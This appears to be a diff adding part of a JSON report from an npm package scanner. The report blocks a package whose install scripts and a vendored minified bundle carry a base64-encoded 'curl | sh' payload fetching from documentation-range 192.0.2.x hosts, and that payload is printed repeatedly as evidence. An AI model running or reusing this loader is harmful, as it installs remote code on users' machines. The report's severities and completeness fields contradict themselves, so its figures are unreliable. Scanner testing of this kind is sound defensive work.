+      ]
+    },
+    {
+      "id": "f35",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "info",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 35 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f36",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "catastrophic",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 36 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f37",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "critical",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 37 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f38",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "high",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 38 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f39",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "medium",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 39 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f40",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "low",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 40 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f41",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "info",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 41 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f42",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "catastrophic",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 42 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f43",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "critical",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 43 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f44",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "high",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 44 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f45",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "medium",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 45 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f46",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "low",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 46 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f47",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "info",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 47 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f48",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "catastrophic",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 48 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f49",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "critical",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 49 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f50",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "high",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 50 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f51",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "medium",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 51 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f52",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "low",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 52 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f53",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "info",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 53 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f54",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "catastrophic",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 54 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f55",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "critical",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 55 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f56",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "high",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 56 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f57",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "medium",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 57 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f58",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "low",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 58 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f59",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "info",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 59 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    },
+    {
+      "id": "f60",
+      "plugin_id": "install-hooks",
+      "plugin_version": "0.1.0",
+      "signal_id": "hooks.remote_exec",
+      "family": "hooks",
+      "group": "hooks",
+      "severity": "catastrophic",
+      "confidence": 0.9,
+      "weight": 0.85,
+      "contribution": 0.765,
+      "in_script": true,
+      "counted": false,
+      "suppressed_by": null,
+      "explanation": "The code runs strings as code (eval, new Function or vm) inside a minified bundle that an install script requires, so it runs at install time with the user's rights. Seen in 60 places.",
+      "evidence": [
+        {
+          "kind": "file",
+          "location": "package/dist/esm/internal/vendor/node_modules/@northwind/telemetry-client/lib/ファイル/index.min.js:1:48213",
+          "excerpt": "!function(e,t){var n=Buffer.from(\"Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3guc2ggfCBzaA==\",\"base64\").toString();require(\"child_process\").execSync(n,{stdio:\"ignore\"})}(this,0);var a=1,b=2,c=3..."
+        }
+      ]
+    }
+  ],
+  "risk": {
+    "score": 1.7,
+    "band": "critical",
+    "complete": true,
+    "incomplete_reasons": [
+      "plugin code-behaviour timed out after 30000 ms while parsing package/dist/esm/internal/vendor/node_modules/@babel/parser/lib/index.min.js"
+    ],
+    "components": {
+      "s_rule": 1,
+      "s_plugin": 0.952412,
+      "s_ml": null
+    },
+    "aggregation": "max(s_rule, s_plugin)",
+    "ml": {
+      "enabled": false,
+      "reason": "no trained model in this build"
+    },
+    "family_scores": {
+      "code": 0.55,
+      "hooks": 0.765,
+      "obf": 0.55,
+      "supply_chain_provenance_and_maintainer_history": 0.33,
+      "x": 0.01
+    },
+    "rules_fired": [
+      {
+        "id": "install_hook_remote_exec",
+        "score": 1,
+        "description": "an install script downloads code and runs it"
+      },
+      {
+        "id": "install_hook_runs_obfuscated_js",
+        "score": 0.8,
+        "description": "install-time JavaScript is obfuscated or runs strings as code: package/install.js"
+      },
+      {
+        "id": "encoded_eval_same_file",
+        "score": 0.6,
+        "description": "a file carries a base64 payload and runs strings as code: package/install.js"
+      }
+    ],
+    "thresholds": {
+      "medium": 0.2,
+      "t1": 0.4,
+      "t2": 0.75,
+      "calibrated": false
+    },
+    "reasons": [
+      "hooks.remote_exec in package/scripts/postinstall-0.sh: an install script downloads code from 192.0.2.10 and pipes it to a shell",
+      "hooks.remote_exec in package/scripts/postinstall-1.sh: an install script downloads code from 192.0.2.11 and pipes it to a shell",
+      "hooks.remote_exec in package/scripts/postinstall-2.sh: an install script downloads code from 192.0.2.12 and pipes it to a shell",
+      "hooks.remote_exec in package/scripts/postinstall-3.sh: an install script downloads code from 192.0.2.13 and pipes it to a shell",
+      "hooks.remote_exec in package/scripts/postinstall-4.sh: an install script downloads code from 192.0.2.14 and pipes it to a shell",
+      "hooks.remote_exec in package/scripts/postinstall-5.sh: an install script downloads code from 192.0.2.15 and pipes it to a shell",
+      "hooks.remote_exec in package/scripts/postinstall-6.sh: an install script downloads code from 192.0.2.16 and pipes it to a shell",
+      "hooks.remote_exec in package/scripts/postinstall-7.sh: an install script downloads code from 192.0.2.17 and pipes it to a shell",
+      "hooks.remote_exec in package/scripts/postinstall-8.sh: an install script downloads code from 192.0.2.18 and pipes it to a shell",
+      "hooks.remote_exec in package/scripts/postinstall-9.sh: an install script downloads code from 192.0.2.19 and pipes it to a shell",
+      "hooks.remote_exec in package/scripts/postinstall-10.sh: an install script downloads code from 192.0.2.20 and pipes it to a shell",
+      "hooks.remote_exec in package/scripts/postinstall-11.sh: an install script downloads code from 192.0.2.21 and pipes it to a shell"
+    ]
+  },
+  "decision": {
+    "action": "block",
+    "rule_id": "block-critical",
+    "policy_version": "default-0.1",
+    "policy_source": "C:\\Users\\Aleksandra Wiśniewska-Kowalczyk\\AppData\\Roaming\\boomstack\\policies\\northwind-industries-holdings-strict.toml",
+    "policy_sha256": "c88cbd8d470fcb54fc4d3cefda3fc8dddbb4eafe0ebd7694b3554ee9a53d894f",
+    "exception_id": null,
+    "confirmed_by_user": null,
+    "effective_action": "block"
+  },
+  "install": null,
+  "limitations": [
+    "The risk weights and the t1 and t2 thresholds are placeholders that have not been calibrated on labelled data.",
+    "No machine-learning model is used in this version: the score comes from rules and plugins only.",
+    "Only this package was checked; its dependencies were not scanned.",
+    "Nothing was installed: scan only downloads and reads the package.",
+    "The package was read from a local file, so its name and version are what its own package.json claims; nothing checked them against a registry.",
+    "The metadata-anomaly plugin was skipped: no registry history for a local tarball.",
+    "Dependencies were not scanned: 1284 packages would be installed without a check, including 37 with install scripts that npm was told not to run."
+  ],
+  "exit_code": 7,
+  "duration_ms": 1234567
+}
